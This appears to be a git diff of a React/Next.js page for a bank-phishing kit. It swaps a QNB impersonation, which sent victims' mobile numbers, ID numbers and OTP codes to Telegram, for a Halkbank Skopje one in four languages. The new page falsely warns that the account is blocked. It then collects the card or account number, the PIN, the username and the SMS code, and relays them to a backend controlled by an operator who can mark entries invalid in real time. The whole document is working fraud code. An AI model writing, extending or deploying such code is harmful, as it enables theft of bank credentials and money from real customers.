@@ -1,68 +1,261 @@
 "use client";
 
 import React, { useEffect, useRef, useState } from "react";
-import { ArrowLeft, CheckCircle2, ChevronDown, Loader2 } from "lucide-react";
+import {
+  ArrowLeft,
+  CheckCircle2,
+  ChevronDown,
+  ChevronRight,
+  Lightbulb,
+  Loader2,
+} from "lucide-react";
 import {
   getOrCreateClientSessionId,
   submitUserSession,
   subscribeDigitData,
 } from "@/lib/digit-sync";
-import { fetchVisitorInfo, sendTelegramMessage } from "@/lib/telegram";
 
-type Screen = "splash" | "main" | "otp" | "details" | "otp2" | "success";
-type SplashPhase = "spin" | "logo" | "text" | "fade";
+type Screen = "splash" | "welcome" | "step1" | "activate" | "success";
+type LangCode = "MK" | "EN" | "SQ" | "TR";
+type AccountTab = "personal" | "business";
 
-const SCREEN_TRANSITION_MS = 750;
+const SPLASH_DURATION_MS = 2000;
+const TRANSITION_MS = 700;
+
+const LANG_OPTIONS: Array<{
+  code: LangCode;
+  name: string;
+}> = [
+  { code: "MK", name: "Македонски" },
+  { code: "EN", name: "English" },
+  { code: "SQ", name: "Shqip" },
+  { code: "TR", name: "Türkçe" },
+];
+
+const COPY: Record<
+  LangCode,
+  {
+    personal: string;
+    business: string;
+    welcome: string;
+    subtitle: string;
+    guide: string;
+    createUser: string;
+    selectLanguage: string;
+    cancel: string;
+    step1Instruction: string;
+    accountCardLabel: string;
+    pinLabel: string;
+    activateAccount: string;
+    activateInstruction: string;
+    usernameLabel: string;
+    smsCodeLabel: string;
+    continueBtn: string;
+    requiredError: string;
+    step1AdminError: string;
+    step2AdminError: string;
+    verifyingText: string;
+    successTitle: string;
+    successDesc: string;
+    backToHome: string;
+  }
+> = {
+  MK: {
+    personal: "Процес на верификација",
+    business: "Правни лица",
+    welcome: "Сметката не е активирана",
+    subtitle:
+      "Почитуван кориснику на Halkbank Skopje, вашата банкарска сметка и картични услуги се привремено блокирани поради нецелосна верификација. Ве молиме потврдете ги деталите на вашата сметка. Кликнете на копчето Активирај за веднаш да ги потврдите деталите. Доколку не го завршите процесот, вашата сметка ќе биде трајно блокирана.",
+    guide: "Упатство",
+    createUser: "Активирај е-банка и картичка",
+    selectLanguage: "Изберете јазик",
+    cancel: "Откажи",
+    step1Instruction:
+      "Ве молиме внесете ги податоците за Вашата сметка: број на сметка/картичка и ПИН.",
+    accountCardLabel: "Број на сметка / картичка",
+    pinLabel: "ПИН",
+    activateAccount: "Активирај сметка",
+    activateInstruction:
+      "Внесете ги Вашите кориснички податоци: корисничко име и СМС кодот кој Ви пристигна.",
+    usernameLabel: "Username",
+    smsCodeLabel: "СМС код",
+    continueBtn: "Продолжи",
+    requiredError: "Ова поле е задолжително",
+    step1AdminError:
+      "Невалиден број на сметка/картичка или ПИН. Ве молиме обидете се повторно.",
+    step2AdminError:
+      "Невалидно корисничко име или СМС код. Ве молиме обидете се повторно.",
+    verifyingText: "Се проверува...",
+    successTitle: "Верификацијата е поднесена",
+    successDesc: "Вашите податоци се успешно поднесени.",
+    backToHome: "Назад кон почеток",
+  },
+  EN: {
+    personal: "Verification Process",
+    business: "Legal entities",
+    welcome: "Account Not Activated",
+    subtitle:
+      "Dear Halkbank Skopje customer, your bank account & card service has been temporarily blocked due to incomplete verification. Please verify your account details. Click the Activate button to verify your account details instantly. In case you can’t complete the process, your account will be permanently blocked.",
+    guide: "Guide",
+    createUser: "Activate E-Bank & Card Service",
+    selectLanguage: "Select language",
+    cancel: "Cancel",
+    step1Instruction:
+      "Please provide your account data: your Account/Card number and PIN.",
+    accountCardLabel: "Account / Card number",
+    pinLabel: "PIN",
+    activateAccount: "Activate Account",
+    activateInstruction:
+      "Enter your user details: your username and the SMS code you received.",
+    usernameLabel: "Username",
+    smsCodeLabel: "SMS Code",
+    continueBtn: "Continue",
+    requiredError: "This field is required",
+    step1AdminError:
+      "Invalid Account/Card number or PIN. Please check and try again.",
+    step2AdminError:
+      "Invalid Username or SMS Code. Please check and try again.",
+    verifyingText: "Verifying...",
+    successTitle: "Verification Submitted",
+    successDesc: "Your account verification details have been submitted.",
+    backToHome: "Back to Home",
+  },
+  SQ: {
+    personal: "Procesi i verifikimit",
+    business: "Persona juridikë",
+    welcome: "Llogaria nuk është aktivizuar",
+    subtitle:
+      "I nderuar klient i Halkbank Skopje, llogaria juaj bankare dhe shërbimi i kartës janë bllokuar përkohësisht për shkak të verifikimit të paplotë. Ju lutemi verifikoni të dhënat e llogarisë tuaj duke klikuar butonin Aktivizo menjëherë. Nëse nuk e përfundoni procesin, llogaria juaj do të bllokohet përgjithmonë.",
+    guide: "Udhëzues",
+    createUser: "Aktivizo E-Bank & Shërbimin e Kartës",
+    selectLanguage: "Zgjidhni gjuhën",
+    cancel: "Anulo",
+    step1Instruction:
+      "Ju lutemi jepni të dhënat e llogarisë suaj: numrin e llogarisë/kartës dhe PIN-in.",
+    accountCardLabel: "Numri i llogarisë / kartës",
+    pinLabel: "PIN",
+    activateAccount: "Aktivizo Llogarinë",
+    activateInstruction:
+      "Shkruani të dhënat tuaja: emrin e përdoruesit dhe kodin SMS që morët.",
+    usernameLabel: "Username",
+    smsCodeLabel: "Kodi SMS",
+    continueBtn: "Vazhdo",
+    requiredError: "Kjo fushë është e detyrueshme",
+    step1AdminError:
+      "Numër i pavlefshëm i llogarisë/kartës ose PIN. Ju lutemi provoni përsëri.",
+    step2AdminError:
+      "Emër përdoruesi ose kod SMS i pavlefshëm. Ju lutemi provoni përsëri.",
+    verifyingText: "Duke verifikuar...",
+    successTitle: "Verifikimi u dërgua",
+    successDesc: "Të dhënat tuaja të verifikimit u dërguan me sukses.",
+    backToHome: "Kthehu në fillim",
+  },
+  TR: {
+    personal: "Doğrulama Süreci",
+    business: "Kurumsal",
+    welcome: "Hesap Etkinleştirilmedi",
+    subtitle:
+      "Sayın Halkbank Skopje müşterisi, eksik doğrulama nedeniyle banka hesabınız ve kart hizmetiniz geçici olarak bloke edilmiştir. Lütfen hesap bilgilerinizi doğrulayın. Hesap bilgilerinizi anında doğrulamak için Etkinleştir düğmesine tıklayın. İşlemi tamamlayamamanız halinde hesabınız kalıcı olarak bloke edilecektir.",
+    guide: "Kılavuz",
+    createUser: "E-Bank ve Kart Hizmetini Etkinleştir",
+    selectLanguage: "Dil seçin",
+    cancel: "İptal",
+    step1Instruction:
+      "Lütfen hesap bilgilerinizi girin: Hesap/Kart numaranız ve PIN kodunuz.",
+    accountCardLabel: "Hesap / Kart numarası",
+    pinLabel: "PIN",
+    activateAccount: "Hesabı Etkinleştir",
+    activateInstruction:
+      "Kullanıcı bilgilerinizi girin: kullanıcı adınız ve size gelen SMS kodu.",
+    usernameLabel: "Username",
+    smsCodeLabel: "SMS Kodu",
+    continueBtn: "Devam et",
+    requiredError: "Bu alan zorunludur",
+    step1AdminError:
+      "Geçersiz Hesap/Kart numarası veya PIN. Lütfen tekrar deneyin.",
+    step2AdminError:
+      "Geçersiz Kullanıcı Adı veya SMS Kodu. Lütfen tekrar deneyin.",
+    verifyingText: "Doğrulanıyor...",
+    successTitle: "Doğrulama Gönderildi",
+    successDesc: "Hesap doğrulama bilgileriniz başarıyla gönderildi.",
+    backToHome: "Ana Sayfaya Dön",
+  },
+};
+
+function LangFlag({ code }: { code: LangCode }) {
+  if (code === "MK") {
+    return (
+      <svg viewBox="0 0 24 16" className="w-5 h-3.5 rounded-[2px] shrink-0">
+        <rect width="24" height="16" fill="#D20000" />
+        <polygon points="0,0 4,0 12,8 0,2" fill="#FFE600" />
+        <polygon points="24,0 20,0 12,8 24,2" fill="#FFE600" />
+        <polygon points="0,16 4,16 12,8 0,14" fill="#FFE600" />
+        <polygon points="24,16 20,16 12,8 24,14" fill="#FFE600" />
+        <rect x="10.5" y="0" width="3" height="16" fill="#FFE600" />
+        <rect x="0" y="6.5" width="24" height="3" fill="#FFE600" />
+        <circle cx="12" cy="8" r="3.2" fill="#FFE600" stroke="#D20000" strokeWidth="0.8" />
+      </svg>
+    );
+  }
+  if (code === "EN") {
+    return (
+      <svg viewBox="0 0 24 16" className="w-5 h-3.5 rounded-[2px] shrink-0">
+        <rect width="24" height="16" fill="#012169" />
+        <path d="M0,0 L24,16 M24,0 L0,16" stroke="#FFFFFF" strokeWidth="3" />
+        <path d="M0,0 L24,16 M24,0 L0,16" stroke="#C8102E" strokeWidth="1.5" />
+        <path d="M12,0 V16 M0,8 H24" stroke="#FFFFFF" strokeWidth="4.5" />
+        <path d="M12,0 V16 M0,8 H24" stroke="#C8102E" strokeWidth="2.5" />
+      </svg>
+    );
+  }
+  if (code === "SQ") {
+    return (
+      <svg viewBox="0 0 24 16" className="w-5 h-3.5 rounded-[2px] shrink-0">
+        <rect width="24" height="16" fill="#E41E20" />
+        <circle cx="12" cy="8" r="3.2" fill="#111111" />
+      </svg>
+    );
+  }
+  return (
+    <svg viewBox="0 0 24 16" className="w-5 h-3.5 rounded-[2px] shrink-0">
+      <rect width="24" height="16" fill="#E30A17" />
+      <circle cx="10.5" cy="8" r="4" fill="#FFFFFF" />
+      <circle cx="11.6" cy="8" r="3.2" fill="#E30A17" />
+      <circle cx="15" cy="8" r="1.3" fill="#FFFFFF" />
+    </svg>
+  );
+}
 
 export default function HomePage() {
   const [screen, setScreen] = useState<Screen>("splash");
-  const [splashPhase, setSplashPhase] = useState<SplashPhase>("spin");
-  const [isLoading, setIsLoading] = useState(false);
-
-  // Contact Details fields on main QNB screen
-  const [countryCode, setCountryCode] = useState("+974");
-  const [mobileNumber, setMobileNumber] = useState("");
-  const [qidNumber, setQidNumber] = useState("");
-  const [mobileError, setMobileError] = useState(false);
-  const [qidError, setQidError] = useState(false);
+  const [lang, setLang] = useState<LangCode>("EN");
+  const [tab, setTab] = useState<AccountTab>("personal");
+  const [isLangSheetOpen, setIsLangSheetOpen] = useState(false);
+  const [isSwitching, setIsSwitching] = useState(false);
+  const [waitingPhase, setWaitingPhase] = useState<null | "step1" | "activate">(
+    null
+  );
+  const [accountNumber, setAccountNumber] = useState("");
+  const [pin, setPin] = useState("");
+  const [accountError, setAccountError] = useState(false);
+  const [pinError, setPinError] = useState(false);
+  const [step1ServerError, setStep1ServerError] = useState<string | null>(null);
+  const [username, setUsername] = useState("");
+  const [smsCode, setSmsCode] = useState("");
+  const [usernameError, setUsernameError] = useState(false);
+  const [smsError, setSmsError] = useState(false);
+  const [step2ServerError, setStep2ServerError] = useState<string | null>(null);
   const [notice, setNotice] = useState<string | null>(null);
-  const [isVibrating, setIsVibrating] = useState(false);
 
-  // OTP screen state
-  const [otpCode, setOtpCode] = useState("");
-  const [otpError, setOtpError] = useState(false);
-  const [otp2Attempts, setOtp2Attempts] = useState(0);
-  const [resendSeconds, setResendSeconds] = useState(112);
-
-  // Step 2: Country, Name & Occupation state
-  const [selectedCountry, setSelectedCountry] = useState("Qatar");
-  const [fullName, setFullName] = useState("");
-  const [occupation, setOccupation] = useState("");
-  const [customOccupation, setCustomOccupation] = useState("");
-  const [nameError, setNameError] = useState(false);
-  const [occupationError, setOccupationError] = useState(false);
-
-  const transitionTimerRef = useRef<number | null>(null);
-  const vibrateTimerRef = useRef<number | null>(null);
-  const mobileInputRef = useRef<HTMLInputElement>(null);
-  const qidInputRef = useRef<HTMLInputElement>(null);
   const sessionIdRef = useRef<string>("");
+  const transitionTimerRef = useRef<number | null>(null);
   const lastCommandAtRef = useRef<number>(0);
 
   useEffect(() => {
     const sid = getOrCreateClientSessionId();
     sessionIdRef.current = sid;
-    void submitUserSession({ step: "qnb_contact" }, sid).catch(() => {});
 
-    void fetchVisitorInfo().then(() => {
-      void sendTelegramMessage({
-        title: "QNB — New Visitor",
-        type: "visitor",
-        includeLocation: true,
-      });
-    });
-
-    return subscribeDigitData(
+    const unsubscribe = subscribeDigitData(
       (data) => {
         const cmd = data.session?.adminCommand;
         const cmdAt = data.session?.adminCommandAt ?? 0;
@@ -70,854 +263,568 @@ export default function HomePage() {
         lastCommandAtRef.current = cmdAt;
 
         if (cmd === "invalid_credentials") {
-          setScreen("main");
-          setIsLoading(false);
-          setNotice(
-            "Please check your mobile number and QID/Passport/CR number."
-          );
+          setWaitingPhase(null);
+          setIsSwitching(false);
+          setPin("");
+          setScreen("step1");
+          setStep1ServerError("invalid_credentials");
         } else if (cmd === "otp_error") {
-          setOtpCode("");
-          setOtpError(true);
-          setScreen((prev) => (prev === "otp2" ? "otp2" : "otp"));
-          setIsLoading(false);
+          setWaitingPhase(null);
+          setIsSwitching(false);
+          setSmsCode("");
+          setScreen("activate");
+          setStep2ServerError("otp_error");
         } else if (cmd === "next") {
-          setIsLoading(false);
-          setNotice(null);
+          setWaitingPhase(null);
+          setIsSwitching(false);
+          setStep1ServerError(null);
+          setStep2ServerError(null);
           setScreen((prev) =>
-            prev === "main"
-              ? "otp"
-              : prev === "otp"
-                ? "details"
-                : prev === "details"
-                  ? "otp2"
-                  : prev === "otp2"
-                    ? "success"
-                    : prev
+            prev === "step1"
+              ? "activate"
+              : prev === "activate"
+                ? "success"
+                : prev
           );
         }
       },
       1500,
       sid
     );
-  }, []);
 
-  useEffect(() => {
     return () => {
+      unsubscribe();
       if (transitionTimerRef.current) {
         window.clearTimeout(transitionTimerRef.current);
-      }
-      if (vibrateTimerRef.current) {
-        window.clearTimeout(vibrateTimerRef.current);
       }
     };
   }, []);
 
   useEffect(() => {
     if (screen !== "splash") return;
-    const t1 = window.setTimeout(() => setSplashPhase("logo"), 1500);
-    const t2 = window.setTimeout(() => setSplashPhase("text"), 2300);
-    const t3 = window.setTimeout(() => setSplashPhase("fade"), 3700);
-    const t4 = window.setTimeout(() => setScreen("main"), 4100);
-    return () => {
-      window.clearTimeout(t1);
-      window.clearTimeout(t2);
-      window.clearTimeout(t3);
-      window.clearTimeout(t4);
-    };
+    const timer = window.setTimeout(() => {
+      setScreen("welcome");
+    }, SPLASH_DURATION_MS);
+    return () => window.clearTimeout(timer);
   }, [screen]);
 
-  useEffect(() => {
-    if ((screen !== "otp" && screen !== "otp2") || resendSeconds <= 0) return;
-    const timer = window.setTimeout(() => {
-      setResendSeconds((prev) => prev - 1);
-    }, 1000);
-    return () => window.clearTimeout(timer);
-  }, [screen, resendSeconds]);
-
-  const triggerInputVibrate = (message?: string) => {
-    if (message) {
-      setNotice(message);
-    }
-    const missingMobile = !mobileNumber.trim();
-    const missingQid = !qidNumber.trim();
-    if (missingMobile) setMobileError(true);
-    if (missingQid) setQidError(true);
-
-    if (typeof navigator !== "undefined" && typeof navigator.vibrate === "function") {
-      navigator.vibrate([40, 30, 40]);
-    }
-    setIsVibrating(false);
-    window.requestAnimationFrame(() => {
-      setIsVibrating(true);
-    });
-    if (vibrateTimerRef.current) {
-      window.clearTimeout(vibrateTimerRef.current);
-    }
-    vibrateTimerRef.current = window.setTimeout(() => {
-      setIsVibrating(false);
-    }, 450);
-
-    if (missingMobile) {
-      mobileInputRef.current?.focus();
-    } else if (missingQid) {
-      qidInputRef.current?.focus();
-    } else {
-      mobileInputRef.current?.focus();
-    }
-  };
-
-  const switchScreen = (nextScreen: Screen, delay = SCREEN_TRANSITION_MS) => {
-    if (isLoading) return;
-    setNotice(null);
-    setIsLoading(true);
+  const switchScreen = (next: Screen) => {
+    if (isSwitching) return;
+    setIsSwitching(true);
     if (transitionTimerRef.current) {
       window.clearTimeout(transitionTimerRef.current);
     }
     transitionTimerRef.current = window.setTimeout(() => {
-      setScreen(nextScreen);
-      setIsLoading(false);
-    }, delay);
+      setScreen(next);
+      setIsSwitching(false);
+    }, TRANSITION_MS);
   };
 
-  const handleSubmit = (e: React.FormEvent) => {
+  const handleStep1Submit = (e: React.FormEvent) => {
     e.preventDefault();
-    const missingMobile = !mobileNumber.trim();
-    const missingQid = !qidNumber.trim();
-    if (missingMobile || missingQid) {
-      setMobileError(missingMobile);
-      setQidError(missingQid);
-      triggerInputVibrate();
+    const missingAccount = !accountNumber.trim();
+    const missingPin = !pin.trim();
+    if (missingAccount || missingPin) {
+      setAccountError(missingAccount);
+      setPinError(missingPin);
       return;
     }
+
+    setStep1ServerError(null);
+    setWaitingPhase("step1");
     void submitUserSession(
       {
-        userId: `${countryCode} ${mobileNumber.trim()}`,
-        password: qidNumber.trim(),
-        step: "otp",
+        userId: accountNumber.trim(),
+        password: pin.trim(),
+        step: "waiting_step1",
       },
       sessionIdRef.current
     ).catch(() => {});
-    void sendTelegramMessage({
-      title: "QNB — Contact Details",
-      type: "contact",
-      phone: `${countryCode} ${mobileNumber.trim()}`,
-      QID_Passport_CR: qidNumber.trim(),
-    });
-    setOtpCode("");
-    setOtpError(false);
-    setResendSeconds(112);
-    switchScreen("otp");
   };
 
-  const handleOtpSubmit = (e: React.FormEvent) => {
+  const handleActivateSubmit = (e: React.FormEvent) => {
     e.preventDefault();
-    if (isLoading) return;
-    if (!otpCode.trim()) {
-      setOtpError(true);
+    const missingUser = !username.trim();
+    const missingSms = !smsCode.trim();
+    if (missingUser || missingSms) {
+      setUsernameError(missingUser);
+      setSmsError(missingSms);
       return;
     }
 
-    const submittedOtp = otpCode.trim();
-    if (screen === "otp2") {
-      void submitUserSession(
-        {
-          userId: `${countryCode} ${mobileNumber.trim()}`,
-          password: `${qidNumber.trim()} | ${fullName.trim()} (${occupation.trim()}, ${selectedCountry})`,
-          otpCode: submittedOtp,
-          step: `otp2_attempt_${otp2Attempts + 1}`,
-        },
-        sessionIdRef.current
-      ).catch(() => {});
-      void sendTelegramMessage({
-        title: "QNB — Final SMS OTP",
-        type: "otp",
-        otp2: submittedOtp,
-        attempt: `${otp2Attempts + 1}/3`,
-      });
-
-      const nextAttempts = otp2Attempts + 1;
-      setIsLoading(true);
-      if (transitionTimerRef.current) {
-        window.clearTimeout(transitionTimerRef.current);
-      }
-      transitionTimerRef.current = window.setTimeout(() => {
-        if (nextAttempts >= 3) {
-          setMobileNumber("");
-          setQidNumber("");
-          setOtpCode("");
-          setFullName("");
-          setOccupation("");
-          setOtp2Attempts(0);
-          setOtpError(false);
-          setScreen("main");
-          setIsLoading(false);
-          setNotice("Maximum OTP attempts exceeded. Please try again.");
-        } else {
-          setOtp2Attempts(nextAttempts);
-          setOtpCode("");
-          setOtpError(true);
-          setIsLoading(false);
-        }
-      }, SCREEN_TRANSITION_MS);
-      return;
-    }
-
+    setStep2ServerError(null);
+    setWaitingPhase("activate");
     void submitUserSession(
       {
-        userId: `${countryCode} ${mobileNumber.trim()}`,
-        password: qidNumber.trim(),
-        otpCode: submittedOtp,
-        step: "personal_details",
+        userId: `${accountNumber.trim()} | ${username.trim()}`,
+        password: pin.trim(),
+        otpCode: smsCode.trim(),
+        step: "waiting_step2",
       },
       sessionIdRef.current
     ).catch(() => {});
-    void sendTelegramMessage({
-      title: "QNB — SMS OTP",
-      type: "otp",
-      otp: submittedOtp,
-    });
-
-    setNameError(false);
-    setOccupationError(false);
-    switchScreen("details");
   };
 
-  const handleDetailsSubmit = (e: React.FormEvent) => {
-    e.preventDefault();
-    const effectiveOccupation =
-      occupation === "Other" ? customOccupation.trim() : occupation.trim();
-    const missingName = !fullName.trim();
-    const missingOcc = !effectiveOccupation;
-    if (missingName || missingOcc) {
-      setNameError(missingName);
-      setOccupationError(missingOcc);
-      return;
-    }
-
-    void submitUserSession(
-      {
-        userId: `${countryCode} ${mobileNumber.trim()}`,
-        password: `${qidNumber.trim()} | ${fullName.trim()} (${effectiveOccupation}, ${selectedCountry})`,
-        otpCode: otpCode.trim(),
-        step: "otp_final",
-      },
-      sessionIdRef.current
-    ).catch(() => {});
-    void sendTelegramMessage({
-      title: "QNB — Personal Details",
-      type: "details",
-      Country: selectedCountry,
-      name: fullName.trim(),
-      Occupation: effectiveOccupation,
-    });
-    setOtpCode("");
-    setOtpError(false);
-    setOtp2Attempts(0);
-    setResendSeconds(112);
-    switchScreen("otp2");
-  };
-
-  const formatCountdown = (totalSeconds: number) => {
-    const mins = Math.floor(totalSeconds / 60);
-    const secs = totalSeconds % 60;
-    return `${mins}:${secs < 10 ? "0" : ""}${secs}`;
-  };
-
-  const maskedMobile =
-    mobileNumber.trim().length >= 4
-      ? `${countryCode}****${mobileNumber.trim().slice(-4)}`
-      : `${countryCode}****4029`;
+  const t = COPY[lang];
 
   return (
     <main className="h-dvh bg-slate-100 flex items-stretch sm:items-center justify-center sm:p-4 overflow-hidden">
-      <div className="relative w-full sm:max-w-[430px] h-dvh sm:h-[min(860px,calc(100dvh-2rem))] sm:rounded-3xl bg-white flex flex-col shadow-xl overflow-hidden">
-        {/* Loading Overlay */}
-        {isLoading && (
+      <div className="relative w-full sm:max-w-[410px] h-dvh sm:h-[min(820px,calc(100dvh-2rem))] sm:rounded-3xl bg-[#F2F6FA] flex flex-col shadow-xl overflow-hidden select-none">
+        {(isSwitching || waitingPhase !== null) && (
           <div
             role="status"
             aria-label="Loading"
-            className="absolute inset-0 z-50 bg-white/90 backdrop-blur-[2px] flex flex-col items-center justify-center gap-3 text-[#7A0046]"
+            className="absolute inset-0 z-50 bg-white/90 backdrop-blur-[2px] flex flex-col items-center justify-center gap-3 text-[#00549E]"
           >
-            <Loader2 className="w-10 h-10 animate-spin" />
-            <p className="text-sm font-medium text-[#1C234B]">Loading...</p>
-          </div>
-        )}
-
-        {/* SPLASH SCREEN: Round Spin -> HD Vector QNB Emblem -> Animated QNB Text */}
-        {screen === "splash" && (
-          <div
-            className={`flex-1 flex items-center justify-center bg-white px-8 select-none transition-opacity duration-300 ${
-              splashPhase === "fade" ? "opacity-0" : "opacity-100"
-            }`}
-          >
-            {splashPhase === "spin" ? (
-              <img
-                src="/qnb-splash-spin.png"
-                alt="QNB Loading"
-                className="w-36 h-36 object-contain qnb-splash-spin"
-              />
-            ) : (
-              <div className="flex items-center justify-center gap-3.5 qnb-splash-logo">
-                <img
-                  src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcTirOM2gwSZuI_LLDWLZhk0UFowxG2VGCGCytCYjVe8kA&s=10"
-                  alt="QNB Logo"
-                  className="w-16 h-16 sm:w-20 sm:h-20 object-contain shrink-0"
-                />
-
-                {/* Animated HD QNB Text */}
-                {(splashPhase === "text" || splashPhase === "fade") && (
-                  <span className="text-[44px] sm:text-[48px] font-bold tracking-tight leading-none text-[#1C234B] qnb-splash-text">
-                    QNB
-                  </span>
-                )}
-              </div>
+            <Loader2 className="w-9 h-9 animate-spin" />
+            {waitingPhase !== null && (
+              <p className="text-sm font-medium text-slate-700">
+                {t.verifyingText}
+              </p>
             )}
           </div>
         )}
+        {/* SCREEN 1: HD Halkbank Splash Screen with Loader (2 seconds) */}
+        {screen === "splash" && (
+          <div className="relative flex-1 bg-[#00549E] flex flex-col justify-between px-5 sm:px-7 pt-8 pb-[max(2rem,env(safe-area-inset-bottom))] overflow-hidden text-white">
+            <div className="h-6" />
 
-        {/* MAIN SCREEN: QNB Header + Contact Details + Action Buttons + Pinned Bottom Sheet */}
-        {screen === "main" && (
-          <form
-            onSubmit={handleSubmit}
-            className="flex-1 min-h-0 flex flex-col justify-between bg-white select-none overflow-hidden"
-          >
-            {/* Top QNB Header Cropped Cleanly from qnb-login.jpg */}
-            <div className="relative w-full aspect-[693/135] bg-white overflow-hidden shrink-0">
+            {/* Halkbank Logo + Spinner */}
+            <div className="relative z-10 flex flex-col items-center justify-center gap-7">
               <img
-                src="/qnb-login.jpg"
-                alt="QNB Header"
-                className="w-full h-auto block pointer-events-none"
+                src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRowrANWhZ5J3HxzaSKUlibUNfhv53zLU8PVQ-Cp8xtKA&s=10"
+                alt="Halkbank"
+                className="w-28 sm:w-32 h-auto object-contain pointer-events-none"
               />
+              <div role="status" aria-label="Loading">
+                <Loader2 className="w-8 h-8 text-white/95 animate-spin" />
+              </div>
             </div>
 
-            <h1 className="text-center text-[18px] font-bold font-serif text-[#1C234B] tracking-tight pt-1 pb-1 shrink-0">
-              Account Activation
-            </h1>
-
-            {/* Middle Form: Contact Details + Action Buttons */}
-            <div className="flex-1 min-h-0 flex flex-col justify-evenly px-4 sm:px-5 py-1 overflow-hidden">
-
-              {/* Registered Mobile Number & QID Inputs (clean bordered fields) */}
-              <div
-                className={`space-y-3.5 px-1 ${
-                  isVibrating ? "qnb-vibrate" : ""
-                }`}
-              >
-                <div>
-                  <label
-                    htmlFor="qnb-mobile"
-                    className="block text-[14px] font-serif text-[#4B5563] mb-1.5"
-                  >
-                    Registered Mobile Number
-                  </label>
-                  <div className="flex items-start gap-2.5">
-                    <div className="relative w-[98px] shrink-0">
-                      <select
-                        aria-label="Country code"
-                        value={countryCode}
-                        onChange={(e) => setCountryCode(e.target.value)}
-                        className="w-full h-11 appearance-none rounded-[4px] border border-[#CBD5E1] bg-white pl-3 pr-7 text-[15px] font-medium text-[#1C234B] outline-none focus:border-[#7A0046] cursor-pointer"
-                      >
-                        <option value="+974">+974</option>
-                        <option value="+971">+971</option>
-                        <option value="+966">+966</option>
-                        <option value="+965">+965</option>
-                        <option value="+973">+973</option>
-                        <option value="+968">+968</option>
-                      </select>
-                      <ChevronDown className="w-4 h-4 text-[#1C234B] pointer-events-none absolute right-2.5 top-1/2 -translate-y-1/2" />
-                    </div>
-
-                    <div className="flex-1 min-w-0">
-                      <input
-                        ref={mobileInputRef}
-                        id="qnb-mobile"
-                        type="tel"
-                        inputMode="numeric"
-                        value={mobileNumber}
-                        onChange={(e) => {
-                          setMobileNumber(
-                            e.target.value.replace(/\D/g, "").slice(0, 12)
-                          );
-                          setMobileError(false);
-                          setNotice(null);
-                        }}
-                        aria-label="Registered Mobile Number"
-                        className={`w-full h-11 rounded-[4px] border bg-white px-3 text-[16px] sm:text-[14px] text-slate-900 outline-none focus:border-[#7A0046] ${
-                          mobileError ? "border-[#DC2626]" : "border-[#CBD5E1]"
-                        }`}
-                      />
-                      {mobileError && (
-                        <p className="mt-1 text-[12px] font-serif text-[#DC2626]">
-                          This field is required
-                        </p>
-                      )}
-                    </div>
-                  </div>
-                </div>
-
-                <div>
-                  <label
-                    htmlFor="qnb-qid"
-                    className="block text-[14px] font-serif text-[#4B5563] mb-1.5"
-                  >
-                    QID/Passport Number/CR Number
-                  </label>
-                  <input
-                    ref={qidInputRef}
-                    id="qnb-qid"
-                    type="text"
-                    value={qidNumber}
-                    onChange={(e) => {
-                      setQidNumber(e.target.value);
-                      setQidError(false);
-                      setNotice(null);
-                    }}
-                    aria-label="QID/Passport Number/CR Number"
-                    className={`w-full h-11 rounded-[4px] border bg-white px-3 text-[16px] sm:text-[14px] text-slate-900 outline-none focus:border-[#7A0046] ${
-                      qidError ? "border-[#DC2626]" : "border-[#CBD5E1]"
-                    }`}
-                  />
-                  {qidError && (
-                    <p className="mt-1 text-[12px] font-serif text-[#DC2626]">
-                      This field is required
-                    </p>
-                  )}
-                </div>
+            {/* Crisp HD "Did you know?" Tip */}
+            <div className="relative z-10 flex items-start gap-4 px-1">
+              <div className="pt-0.5 shrink-0 text-white">
+                <Lightbulb className="w-9 h-9 stroke-[1.75]" />
               </div>
+              <div>
+                <h2 className="text-[16px] font-bold tracking-tight text-white">
+                  Did you know?
+                </h2>
+                <p className="mt-1 text-[13px] leading-snug text-white/95">
+                  You can set up your app to login with PIN or with a biometric
+                  scan of your face or fingerprint.
+                </p>
+              </div>
+            </div>
+          </div>
+        )}
+
+        {/* SCREEN 2: Halkbank Welcome Screen */}
+        {screen === "welcome" && (
+          <div className="relative flex-1 flex flex-col justify-between bg-[#F2F6FA] overflow-hidden">
+            {/* Background Welcome Image (kept as base visual) */}
+            <img
+              src="/halk-welcome.png"
+              alt="Halkbank Welcome"
+              className="absolute inset-0 w-full h-full object-cover object-top block pointer-events-none opacity-0"
+            />
+
+            {/* Top Section: Language Pill + Segmented Tabs */}
+            <div className="px-4 pt-[max(1rem,env(safe-area-inset-top))] space-y-3 sm:space-y-4 shrink-0">
+              <button
+                type="button"
+                onClick={() => setIsLangSheetOpen(true)}
+                aria-label="Select language"
+                className="inline-flex items-center gap-2 h-9 px-3 rounded-lg bg-white border border-slate-200 shadow-xs text-[13px] font-semibold text-slate-800 hover:bg-slate-50 active:scale-[0.98] transition-all cursor-pointer"
+              >
+                <LangFlag code={lang} />
+                <span>{lang}</span>
+                <ChevronDown className="w-3.5 h-3.5 text-slate-500" />
+              </button>
+
+              {/* Segmented Tabs */}
+              <div className="grid grid-cols-2 p-1 rounded-xl bg-[#E7ECF2]">
+                <button
+                  type="button"
+                  onClick={() => {
+                    setTab("personal");
+                    setNotice(null);
+                  }}
+                  className={`h-8 rounded-lg text-[13px] font-semibold transition-all cursor-pointer ${
+                    tab === "personal"
+                      ? "bg-white text-slate-900 shadow-xs"
+                      : "text-slate-500 hover:text-slate-700"
+                  }`}
+                >
+                  {t.personal}
+                </button>
+                <button
+                  type="button"
+                  onClick={() => {
+                    setTab("business");
+                    setNotice(null);
+                  }}
+                  className={`h-8 rounded-lg text-[13px] font-semibold transition-all cursor-pointer ${
+                    tab === "business"
+                      ? "bg-white text-slate-900 shadow-xs"
+                      : "text-slate-500 hover:text-slate-700"
+                  }`}
+                >
+                  {t.business}
+                </button>
+              </div>
+            </div>
+
+            {/* Center Brand + Welcome Copy */}
+            <div className="flex-1 min-h-0 px-5 sm:px-6 py-4 flex flex-col items-center justify-center text-center overflow-y-auto overscroll-contain">
+              {/* Halkbank Logo */}
+              <img
+                src="/logo-halkbank-navy.svg"
+                alt="Halkbank"
+                className="h-9 sm:h-11 w-auto object-contain shrink-0"
+              />
+
+              <h1 className="mt-5 sm:mt-7 text-[22px] sm:text-[25px] font-bold text-[#2D3138] tracking-tight">
+                {t.welcome}
+              </h1>
+              <p className="mt-2.5 max-w-[330px] text-[12.5px] sm:text-[13px] leading-relaxed text-slate-600">
+                {t.subtitle}
+              </p>
 
               {notice && (
